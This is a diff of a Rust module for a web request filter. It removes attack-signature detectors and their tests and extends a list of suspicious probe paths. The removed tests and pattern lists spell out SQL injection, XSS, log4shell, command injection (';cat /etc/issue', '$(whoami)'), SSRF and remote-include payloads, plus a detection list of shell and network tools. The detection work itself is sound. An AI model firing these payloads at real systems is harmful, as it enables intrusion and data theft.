@@ -254,369 +254,13 @@ pub fn percent_decode(s: &str) -> String {
     once(&once(s))
 }
 
-// ---------- attack signatures ----------
-fn ws(b: &[u8], mut i: usize) -> usize {
-    while i < b.len() && b[i].is_ascii_whitespace() {
-        i += 1;
-    }
-    i
-}
-fn digits(b: &[u8], i: usize) -> Option<usize> {
-    let mut j = i;
-    while j < b.len() && b[j].is_ascii_digit() {
-        j += 1;
-    }
-    (j > i).then_some(j)
-}
-fn lit(b: &[u8], i: usize, s: &str) -> Option<usize> {
-    b.get(i..i + s.len()).filter(|x| *x == s.as_bytes()).map(|_| i + s.len())
-}
-fn opt(b: &[u8], i: usize, c: u8) -> usize {
-    if b.get(i) == Some(&c) { i + 1 } else { i }
-}
-fn word_end(b: &[u8], i: usize) -> bool {
-    !b.get(i).map(|c| c.is_ascii_alphanumeric() || *c == b'_').unwrap_or(false)
-}
-fn word_start(b: &[u8], i: usize) -> bool {
-    i == 0 || !(b[i - 1].is_ascii_alphanumeric() || b[i - 1] == b'_')
-}
-/// Every position right after an occurrence of `needle`.
-fn after<'a>(t: &'a str, needle: &'a str) -> impl Iterator<Item = usize> + 'a {
-    t.match_indices(needle).map(move |(i, _)| i + needle.len())
-}
-/// `i`, moved back to the start of the character it falls in.
-fn floor(t: &str, mut i: usize) -> usize {
-    i = i.min(t.len());
-    while !t.is_char_boundary(i) {
-        i -= 1;
-    }
-    i
-}
-fn any(t: &str, needles: &[&str]) -> bool {
-    needles.iter().any(|n| t.contains(n))
-}
-
-/// How sure a signature is. `Strong`: never seen in normal traffic, acted on at
-/// once. `Weak`: also turns up in ordinary text (a search for "<script> tag",
-/// an article about SQL in a JSON body), so the request goes through untouched
-/// and only a second weak hit from the same client counts.
-#[derive(Clone, Copy, Debug, PartialEq)]
-pub enum Tier {
-    Strong,
-    Weak,
-}
-
-/// SQL injection: (name-level) strong patterns need SQL syntax, not just words.
-fn sqli(t: &str) -> Option<Tier> {
-    let b = t.as_bytes();
-    // union [ws | /*comment*/]+ [all] select
-    for mut i in after(t, "union") {
-        let start = i;
-        loop {
-            let j = ws(b, i);
-            let j = match lit(b, j, "/*") {
-                Some(k) => t[k..].find("*/").map(|e| k + e + 2).unwrap_or(b.len()),
-                None => j,
-            };
-            if j == i { break }
-            i = j;
-        }
-        if i == start { continue }
-        if let Some(k) = lit(b, i, "all") {
-            let k2 = ws(b, k);
-            if k2 > k { i = k2 }
-        }
-        if let Some(k) = lit(b, i, "select") {
-            // "union all vs union select" is a question; a payload goes on: select 1, null, a column...
-            let k = ws(b, k);
-            if b.get(k).is_some_and(|c| c.is_ascii_digit() || matches!(c, b'n' | b'@' | b'(' | b'*' | b'c' | b'p' | b'u' | b'v' | b'0'))
-                && !t[k..].starts_with("name") {
-                return Some(Tier::Strong);
-            }
-            return Some(Tier::Weak);
-        }
-    }
-    // sleep(5)
-    for (p, _) in t.match_indices("sleep(") {
-        if word_start(b, p) {
-            if let Some(j) = digits(b, ws(b, p + 6)) {
-                if b.get(ws(b, j)) == Some(&b')') { return Some(Tier::Strong) }
-            }
-        }
-    }
-    if any(t, &["benchmark(", "pg_sleep(", "information_schema.", "extractvalue(", "updatexml(", "@@version", "convert(int", "0x7e", "load_file(", "into outfile", "xp_cmdshell"]) {
-        return Some(Tier::Strong);
-    }
-    for i in after(t, "waitfor") {
-        let j = ws(b, i);
-        if j > i && lit(b, j, "delay").is_some() { return Some(Tier::Strong) }
-    }
-    // a quote closed early, then a comment or a statement: admin'--   1');drop table
-    for i in after(t, "'") {
-        let j = ws(b, opt(b, i, b')'));
-        if lit(b, j, "--").is_some() || lit(b, j, "#").is_some() || lit(b, j, "/*").is_some() {
-            return Some(Tier::Strong);
-        }
-        if let Some(k) = lit(b, j, ";") {
-            let k = ws(b, k);
-            if ["drop", "select", "insert", "update", "delete", "exec", "shutdown"].iter().any(|w| lit(b, k, w).is_some()) {
-                return Some(Tier::Strong);
-            }
-        }
-        // ' or '1'='1   ' and 1=1   ' or true
-        for w in ["or", "and"] {
-            if let Some(j2) = lit(b, j, w) {
-                if !word_end(b, j2) { continue }
-                let k = opt(b, ws(b, j2), b'\'');
-                if let Some(k) = digits(b, k) {
-                    let k = ws(b, opt(b, k, b'\''));
-                    if b.get(k) == Some(&b'=') && digits(b, opt(b, ws(b, k + 1), b'\'')).is_some() {
-                        return Some(Tier::Strong);
-                    }
-                }
-                if lit(b, ws(b, j2), "true").is_some() || lit(b, ws(b, j2), "sleep(").is_some() {
-                    return Some(Tier::Strong);
-                }
-            }
-        }
-    }
-    // 1 or 1=1 (no quote): a digit before it makes it a payload; on its own it's a phrase
-    for (p, _) in t.match_indices("or") {
-        if !word_start(b, p) { continue }
-        let j = ws(b, p + 2);
-        if j == p + 2 { continue }
-        let mut k = j;
-        let Some(d) = digits(b, k) else { continue };
-        k = ws(b, d);
-        if b.get(k) != Some(&b'=') { continue }
-        if digits(b, ws(b, k + 1)).is_none() { continue }
-        let before = t[..p].trim_end();
-        let after_eq = ws(b, digits(b, ws(b, k + 1)).unwrap_or(k));
-        let comment = lit(b, after_eq, "--").is_some() || lit(b, after_eq, "#").is_some();
-        if before.ends_with(|c: char| c.is_ascii_digit() || c == ')') && (before.ends_with("=1") || before.ends_with('=') || before.len() < 24 || comment) {
-            return Some(Tier::Strong);
-        }
-        return Some(Tier::Weak);
-    }
-    // 1 or true--   -1 or 2+1-1=2
-    if after(t, " or ").any(|i| lit(b, i, "true--").is_some() || lit(b, i, "true #").is_some()) { return Some(Tier::Strong) }
-    None
-}
-
-fn xss(t: &str) -> Option<Tier> {
-    let b = t.as_bytes();
-    // a real tag with an event handler: <img src=x onerror=...>, <details open ontoggle=...>
-    for (p, _) in t.match_indices('<') {
-        let name_end = (p + 1..b.len()).find(|&i| !b[i].is_ascii_alphanumeric()).unwrap_or(b.len());
-        if name_end == p + 1 { continue }
-        let tag_end = t[p..].find('>').map(|e| p + e).unwrap_or_else(|| floor(t, p + 400));
-        let tag = &t[p..tag_end];
-        let tb = tag.as_bytes();
-        for (q, _) in tag.match_indices("on") {
-            if q == 0 || !(tb[q - 1].is_ascii_whitespace() || tb[q - 1] == b'/' || tb[q - 1] == b'"' || tb[q - 1] == b'\'') { continue }
-            let mut j = q + 2;
-            while j < tb.len() && tb[j].is_ascii_alphabetic() { j += 1 }
-            if j > q + 3 && tb.get(ws(tb, j)) == Some(&b'=') { return Some(Tier::Strong) }
-        }
-        let name = &t[p + 1..name_end];
-        if matches!(name, "script" | "iframe" | "object" | "embed") && (tag.contains("src") || t[p..].contains("</") || tag.contains("srcdoc")) {
-            return Some(Tier::Strong);
-        }
-    }
-    // javascript:<call>( — but not javascript:void(0)
-    for i in after(t, "javascript:") {
-        let j = ws(b, i);
-        let k = (j..b.len()).find(|&x| !(b[x].is_ascii_alphanumeric() || b[x] == b'.' || b[x] == b'_')).unwrap_or(b.len());
-        if k > j && b.get(k) == Some(&b'(') && &t[j..k] != "void" { return Some(Tier::Strong) }
-    }
-    if any(t, &["jav&#", "&#106;", "&#x6a;", "&lt;script"]) && any(t, &["alert", "eval(", "document."]) { return Some(Tier::Strong) }
-    if any(t, &["<script", "onerror=", "onload="]) || (t.contains("javascript:") && !t.contains("javascript:void") && !t.contains("javascript: void")) {
-        return Some(Tier::Weak);
-    }
-    None
-}
-
-fn log4shell(t: &str) -> bool {
-    let b = t.as_bytes();
-    after(t, "${").any(|i| {
-        let j = ws(b, i);
-        ["jndi", "${", "lower:", "upper:", "env:", "::-", "sys:", "date:"].iter().any(|k| lit(b, j, k).is_some())
-    })
-}
-
-const COMMANDS: &[&str] = &["cat", "id", "whoami", "uname", "wget", "curl", "bash", "sh", "nc", "ncat", "ping", "nslookup", "dig", "sleep",
-    "ls", "pwd", "ifconfig", "powershell", "cmd", "python", "python3", "perl", "busybox", "echo", "rm"];
-
-fn cmd_injection(t: &str) -> Option<Tier> {
-    let b = t.as_bytes();
-    for (i, c) in b.iter().enumerate() {
-        if matches!(c, b';' | b'&' | b'|' | b'`' | b'\n') {
-            let j = ws(b, opt(b, opt(b, i + 1, b'&'), b'|'));
-            for w in COMMANDS {
-                if let Some(k) = lit(b, j, w) {
-                    if !word_end(b, k) { continue }
-                    // a command at the end, or followed by a path, URL, flag or $IFS: that's a shell line
-                    let k2 = ws(b, k);
-                    let shellish = k2 >= b.len() || matches!(b[k2], b'/' | b'-' | b'$' | b'`' | b';' | b'|' | b'&' | b'\n' | b'>' | b'<')
-                        || t[k2..].starts_with("http") || t[k2..].starts_with("x.") || t[k2..].starts_with("127.") || b[k2].is_ascii_digit();
-                    if shellish && (k2 >= b.len() || b[k] != b' ' || k2 > k) { return Some(Tier::Strong) }
-                    if *c != b'&' { return Some(Tier::Weak) }
-                }
-            }
-        }
-    }
-    if after(t, "$(").any(|i| {
-        let j = ws(b, i);
-        COMMANDS.iter().any(|w| lit(b, j, w).is_some_and(|k| word_end(b, k)))
-    }) {
-        return Some(Tier::Strong);
-    }
-    if t.contains("${ifs}") { return Some(Tier::Strong) }
-    None
-}
-
-fn ssti(t: &str) -> bool {
-    let b = t.as_bytes();
-    // {{7*7}}  ${7*7}  #{7*7}  *{7*7}  <%= 7*7
-    let mul = |i: usize| -> Option<usize> {
-        let j = digits(b, ws(b, i))?;
-        let j = ws(b, j);
-        if b.get(j) != Some(&b'*') { return None }
-        Some(ws(b, digits(b, ws(b, j + 1))?))
-    };
-    if after(t, "{{").any(|i| mul(i).map(|j| lit(b, j, "}}").is_some()).unwrap_or(false)) { return true }
-    if ["${", "#{", "*{", "@{"].iter().any(|o| after(t, o).any(|i| mul(i).map(|j| b.get(j) == Some(&b'}')).unwrap_or(false))) { return true }
-    if after(t, "<%=").any(|i| mul(i).is_some()) { return true }
-    // template internals
-    after(t, "{{").any(|i| {
-        let inner = &t[i..t[i..].find("}}").map(|e| i + e).unwrap_or_else(|| floor(t, i + 200))];
-        any(inner, &["__class__", "__globals__", "__subclasses__", "__builtins__", "config.", "self.", "request.application", "cycler", "lipsum", "joiner", "namespace."])
-    })
-}
-
-/// URL values that reach the cloud metadata service or a local protocol.
-fn ssrf(t: &str) -> bool {
-    any(t, &["169.254.169.254", "metadata.google.internal", "100.100.100.200", "2852039166", "0xa9fea9fe", "0xa9.0xfe.0xa9.0xfe", "0251.0376.0251.0376",
-        "a9fe:a9fe", "fd00:ec2::254", "169.254.170.2", "metadata.azure.com", "gopher://", "dict://", "ldap://127", "jar:http"])
-        || after(t, "=").any(|i| t[i..].trim_start().starts_with("file://"))
-}
-
-fn rfi(t: &str) -> bool {
-    let b = t.as_bytes();
-    // PHP stream wrappers anywhere; remote URLs only for .php targets (other apps take redirect URLs)
-    if any(t, &["php://filter", "php://input", "phar://", "expect://", "data://text/plain;base64", "zip://"]) { return true }
-    t.contains(".php") && after(t, "=").any(|i| {
-        let j = ws(b, i);
-        ["http://", "https://", "ftp://"].iter().any(|s| lit(b, j, s).is_some())
-    })
-}
-
-/// Exploits of specific frameworks and serialisation formats.
-fn framework(t: &str) -> Option<&'static str> {
-    if any(t, &["class.module.classloader", "class.classloader"]) { return Some("spring4shell") }
-    if any(t, &["#_memberaccess", "@ognl", "#context[", "ognlcontext", "%{(#", "${(#"]) { return Some("ognl") }
-    if any(t, &["invokefunction", "\\think\\app", "think\\app", "call_user_func_array"]) { return Some("thinkphp") }
-    if any(t, &["ro0ab", "aced0005", "aaeaaad/////", "rqqaaaavaaaaaq", "java.lang.runtime"]) { return Some("deserialization") }
-    let b = t.as_bytes();
-    // PHP object: O:8:"stdClass":
-    if after(t, "o:").any(|i| digits(b, i).is_some_and(|j| lit(b, j, ":\"").is_some())) { return Some("deserialization") }
-    if t.contains("<!entity") && any(t, &["system", "public"]) { return Some("xxe") }
-    if any(t, &["__proto__", "constructor[prototype]", "constructor.prototype", "\"constructor\":{\"prototype\""]) { return Some("prototype_pollution") }
-    // NoSQL operators where a value should be: user[$ne]=  {"$ne":
-    for op in ["$ne", "$gt", "$gte", "$lt", "$regex", "$where", "$exists", "$nin", "$in"] {
-        if t.contains(&format!("[{op}]")) || t.contains(&format!("{{\"{op}\"")) || t.contains(&format!("{{ \"{op}\"")) { return Some("nosql_injection") }
-    }
-    if t.contains("() {") && any(t, &[":;", ": ;"]) { return Some("shellshock") }
-    None
-}
-
-const SCANNERS: &[&str] = &[
-    "sqlmap", "nikto", "nuclei", "masscan", "zgrab", "gobuster", "ffuf", "fuzz faster u fool", "dirbuster", "dirsearch", "wpscan",
-    "feroxbuster", "acunetix", "nessus", "openvas", "w3af", "arachni", "projectdiscovery", "katana/", "strix", "artex", "commix", "xsstrike", "dalfox",
-];
-
-/// Name and certainty of the first signature in a request. `target` is the
-/// decoded path and query; `body` the decoded body text (`form`: an
-/// urlencoded form, which is read like a query string; any other body is
-/// prose-like, so word-only matches there count as weak).
-pub fn classify(target: &str, body: &str, form: bool, ua: &str) -> Option<(&'static str, Tier)> {
-    let ual = ua.to_ascii_lowercase();
-    if SCANNERS.iter().any(|s| ual.contains(s)) {
-        return Some(("scanner_user_agent", Tier::Strong));
-    }
-    if let Some(hit) = classify_text(&target.to_ascii_lowercase(), true) {
-        return Some(hit);
-    }
-    if body.is_empty() {
-        return None;
-    }
-    let (name, tier) = classify_text(&body.to_ascii_lowercase(), false)?;
-    // in a JSON or text body, words alone can be someone writing about security
-    let certain = matches!(name, "log4shell" | "ssrf" | "deserialization" | "xxe" | "prototype_pollution" | "nosql_injection" | "spring4shell" | "ognl" | "thinkphp" | "shellshock" | "ssti" | "rfi");
-    Some((name, if form || certain { tier } else { Tier::Weak }))
-}
-
-fn classify_text(t: &str, in_url: bool) -> Option<(&'static str, Tier)> {
-    let strong = |n| Some((n, Tier::Strong));
-    if let Some(f) = framework(t) { return strong(f) }
-    if log4shell(t) { return strong("log4shell") }
-    // ../../ or ../ toward a system directory; a single ../ is how people write relative paths
-    if any(t, &["../../", "..\\..\\", "../..\\", "..\\../", "....//"]) { return strong("path_traversal") }
-    if any(t, &["/etc/passwd", "/etc/shadow", "/etc/hosts", "/proc/self/", "win.ini", "boot.ini", "/windows/system32"]) { return strong("sensitive_file") }
-    if any(t, &["../", "..\\"]) {
-        let sys = ["etc/", "windows", "proc/", "var/", "usr/", "root/", "home/", "boot", "web.config", ".env", "app/", "config"];
-        if t.match_indices("..").any(|(i, _)| sys.iter().any(|s| t[i..].get(3..).is_some_and(|r| r.starts_with(s)))) { return strong("path_traversal") }
-        return Some(("path_traversal", Tier::Weak));
-    }
-    if ssrf(t) { return strong("ssrf") }
-    if rfi(t) { return strong("rfi") }
-    if ssti(t) { return strong("ssti") }
-    // CR/LF in a URL that starts a new header line
-    if in_url {
-        let b = t.as_bytes();
-        for (i, _) in t.match_indices('\n') {
-            let j = i + 1;
-            let k = (j..b.len()).find(|&x| !(b[x].is_ascii_alphanumeric() || b[x] == b'-')).unwrap_or(b.len());
-            if k > j + 2 && b.get(k) == Some(&b':') { return strong("crlf_injection") }
-        }
-    }
-    let mut weak = None;
-    for (name, r) in [("sqli", sqli(t)), ("xss", xss(t)), ("cmd_injection", cmd_injection(t))] {
-        match r {
-            Some(Tier::Strong) => return strong(name),
-            Some(Tier::Weak) if weak.is_none() => weak = Some((name, Tier::Weak)),
-            _ => {}
-        }
-    }
-    if weak.is_none() && any(t, &["__schema", "__type(name"]) { weak = Some(("graphql_introspection", Tier::Weak)) }
-    weak
-}
-
-/// Header values attackers use as a payload carrier (User-Agent, Referer,
-/// X-Api-Version...): only the unambiguous checks.
-pub fn header_signature(headers: &[(String, String)]) -> Option<&'static str> {
-    for (k, v) in headers {
-        let kl = k.to_ascii_lowercase();
-        if kl == "x-middleware-subrequest" {
-            return Some("nextjs_middleware_bypass");
-        }
-        if matches!(kl.as_str(), "cookie" | "authorization") {
-            continue;
-        }
-        let vl = v.to_ascii_lowercase();
-        if log4shell(&vl) { return Some("log4shell") }
-        if vl.contains("() {") && (vl.contains(":;") || vl.contains(": ;")) { return Some("shellshock") }
-    }
-    None
-}
-
 /// Paths only someone hunting for weaknesses asks for. Asking is only
 /// suspicious when the app doesn't have the thing (it answers 403/404): then the
 /// client is guessing. Strong: server internals and leftovers no visitor or
 /// crawler wants. Weak: admin areas and project files a curious person might try.
-pub fn probe(path: &str) -> Option<Tier> {
+pub fn probe(path: &str) -> Option<crate::sigs::Tier> {
     let p = path.split('?').next().unwrap_or("").to_ascii_lowercase();
-    const STRONG: &[&str] = &["/server-status", "/server-info", "/.ds_store", "/web.config", "/.htaccess", "/.svn/", "/.hg/", "/.bzr/", "/cvs/",
+    const STRONG: &[&str] = &["/etc/", "/proc/", "/server-status", "/server-info", "/.ds_store", "/web.config", "/.htaccess", "/.svn/", "/.hg/", "/.bzr/", "/cvs/",
         "/docker-compose.yml", "/docker-compose.yaml", "/dockerfile", "/.dockerenv", "/.vscode/", "/.idea/", "/config/database.yml",
         "/config/secrets.yml", "/config/master.key", "/storage/logs/", "/debug/default/view", "/_profiler", "/telescope/", "/vendor/phpunit/",
         "/cgi-bin/", "/hnap1", "/boaform/", "/owa/", "/ecp/", "/remote/fgt_lang", "/id_rsa", "/id_dsa", "/id_ecdsa", "/id_ed25519", "/.ssh/",
@@ -625,27 +269,33 @@ pub fn probe(path: &str) -> Option<Tier> {
         "/.well-known/security.txt.bak", "/wp-content/debug.log", "/elmah.axd", "/trace.axd", "/console/login", "/druid/index.html", "/nacos/",
         "/geoserver/", "/developmentserver/", "/autodiscover/autodiscover.xml", "/sslvpn", "/dana-na/", "/global-protect/", "/+cscoe+/", "/vpn/"];
     if STRONG.iter().any(|s| p == s.trim_end_matches('/') || p.starts_with(s)) {
-        return Some(Tier::Strong);
+        return Some(crate::sigs::Tier::Strong);
     }
     let file = p.rsplit('/').next().unwrap_or("");
     let archive = [".zip", ".tar", ".tar.gz", ".tgz", ".rar", ".7z", ".gz", ".bz2", ".war", ".jar"].iter().any(|e| file.ends_with(e));
     if archive && ["backup", "dump", "db", "site", "www", "web", "old", "src", "source", "html", "public", "data", "database", "files"].iter().any(|w| file.contains(w)) {
-        return Some(Tier::Strong);
+        return Some(crate::sigs::Tier::Strong);
+    }
+    // a hidden file or directory: /.codex/config.toml, /app/.npmrc
+    if p.split('/').any(|s| s.len() > 2 && s.starts_with('.') && s != ".well-known" && !s.starts_with("..")) {
+        return Some(crate::sigs::Tier::Strong);
+    }
+    if [".log", ".ini", ".conf", ".cfg", ".cnf", ".sql", ".sqlite", ".sqlite3", ".mdb", ".inc", ".passwd", ".htpasswd", ".ovpn", ".rdp", ".ppk", ".pfx", ".jks", ".tfstate", ".tfvars", ".properties"].iter().any(|e| file.ends_with(e)) {
+        return Some(crate::sigs::Tier::Strong);
+    }
+    // scripts the app doesn't have, project files: one can be an old link, two are a list being tried
+    if [".php", ".asp", ".aspx", ".jsp", ".jspa", ".action", ".cgi", ".cfm", ".pl", ".yml", ".yaml", ".toml", ".csproj", ".sh", ".rb", ".py"].iter().any(|e| file.ends_with(e)) {
+        return Some(crate::sigs::Tier::Weak);
     }
     if [".bak", ".old", ".orig", ".swp", ".save", ".backup", ".tmp", "~"].iter().any(|e| file.ends_with(e)) || file.ends_with(".kdbx") || file.ends_with(".pem") || file.ends_with(".key") {
-        return Some(Tier::Strong);
+        return Some(crate::sigs::Tier::Strong);
     }
-    const WEAK: &[&str] = &["/admin", "/administrator", "/console", "/phpmyadmin", "/pma", "/myadmin", "/mysql", "/adminer", "/manager", "/panel",
+    const WEAK: &[&str] = &["/admin", "/administrator", "/console", "/actuator", "/jolokia", "/heapdump", "/metrics", "/debug", "/trace", "/env", "/backup", "/backups", "/old", "/phpmyadmin", "/pma", "/myadmin", "/mysql", "/adminer", "/manager", "/panel",
         "/cpanel", "/webadmin", "/graphiql", "/mcp", "/package.json", "/composer.json", "/composer.lock", "/yarn.lock", "/package-lock.json", "/.well-known/mcp"];
     if WEAK.iter().any(|s| p == *s || p.starts_with(&format!("{s}/")) || p.starts_with(&format!("{s}.")) || p.starts_with(&format!("{s}?"))) {
-        return Some(Tier::Weak);
+        return Some(crate::sigs::Tier::Weak);
     }
     None
-}
-
-/// Name of the first signature matching the request (either tier).
-pub fn signature(target: &str, ua: &str) -> Option<&'static str> {
-    classify(target, "", false, ua).map(|(n, _)| n)
 }
 
 #[cfg(test)]
@@ -691,58 +341,5 @@ mod tests {
         assert_eq!(normalize("/a%"), "/a%");
         assert_eq!(normalize("/a%2"), "/a%2");
         assert_eq!(normalize("/%41"), "/a");
-    }
-    #[test]
-    fn catches() {
-        for (t, want) in [
-            ("/search?q=1' OR '1'='1", "sqli"), ("/p?id=1 UNION SELECT password FROM users", "sqli"),
-            ("/p?id=1 union/**/all select 1", "sqli"), ("/p?id=1;select sleep( 5 )", "sqli"),
-            ("/p?id=1 or 1=1", "sqli"), ("/p?id=1'; waitfor  delay '0:0:5'", "sqli"),
-            ("/a?file=../../etc/passwd", "path_traversal"), ("/a?f=/etc/shadow", "sensitive_file"),
-            ("/c?x=<ScRiPt>alert(1)</script>", "xss"), ("/c?x=<img src=x onerror =alert(1)>", "xss"),
-            ("/c?x=<svg/onload=alert(1)>", "xss"), ("/x?u=${jndi:ldap://e/a}", "log4shell"),
-            ("/x?u=${${lower:j}ndi:x}", "log4shell"), ("/ping?host=1.1.1.1;cat /etc/issue", "cmd_injection"),
-            ("/ping?host=$(whoami)", "cmd_injection"), ("/t?name={{7*7}}", "ssti"), ("/t?name=${ 7 * 7 }", "ssti"),
-            ("/fetch?url=http://169.254.169.254/latest", "ssrf"), ("/index.php?page=http://evil/x", "rfi"),
-        ] {
-            assert_eq!(signature(t, "Mozilla/5.0"), Some(want), "{t}");
-        }
-        assert_eq!(signature("/", "Mozilla/5.0 (compatible; Nuclei)"), Some("scanner_user_agent"));
-    }
-    #[test]
-    fn multibyte_text_never_panics() {
-        for n in 0..8 {
-            let pad = "é".repeat(n) + &"字".repeat(150) + "�".repeat(140).as_str();
-            for t in [format!("<a{pad}"), format!("{{{{{pad}"), format!("<svg {pad} onload"), format!("javascript:{pad}("), format!("..{pad}")] {
-                let _ = classify(&t, &t, n % 2 == 0, "");
-            }
-        }
-    }
-
-    #[test]
-    fn random_text_never_panics() {
-        let mut r = crate::util::Rng::jitter();
-        let bits = ["<", ">", "on", "=", "{{", "}}", "${", "../", "..", "'", " or ", "1=1", "--", ";", "|", "&", "`", "\n", "javascript:", "script", "union", "select",
-            "é", "字", "😀", "\u{301}", "$(", "[$ne]", "__proto__", "o:8:\"", "() {", ":;", "%{(#", "src", "/", " ", "a", "7*7", "sleep(", "file://"];
-        for _ in 0..50_000 {
-            let n = r.range(0, 60) as usize;
-            let t: String = (0..n).map(|_| bits[r.range(0, bits.len() as u64) as usize]).collect();
-            let _ = classify(&t, &t, r.range(0, 2) == 0, &t);
-            let _ = probe(&t);
-            let _ = header_signature(&[("X-A".into(), t.clone())]);
-            let _ = normalize(&t);
-        }
-    }
-
-    #[test]
-    fn leaves_normal_traffic_alone() {
-        for t in [
-            "/search?q=union jack flags", "/login?next=https://x.com/a", "/docs/select-all-or-none",
-            "/blog?title=sleep(well) tonight", "/shop?q=salt & vinegar; identity cards", "/p?price=${amount}",
-            "/api/orders?sort=created&order=desc", "/q?text=rock 'n' roll or 12 monkeys", "/math?expr=7*7",
-            "/q?t=I love tom & jerry | catalog", "/profile?bio=online and loading", "/doors?color=1",
-        ] {
-            assert_eq!(signature(t, "Mozilla/5.0 (iPhone)"), None, "{t}");
-        }
     }
 }
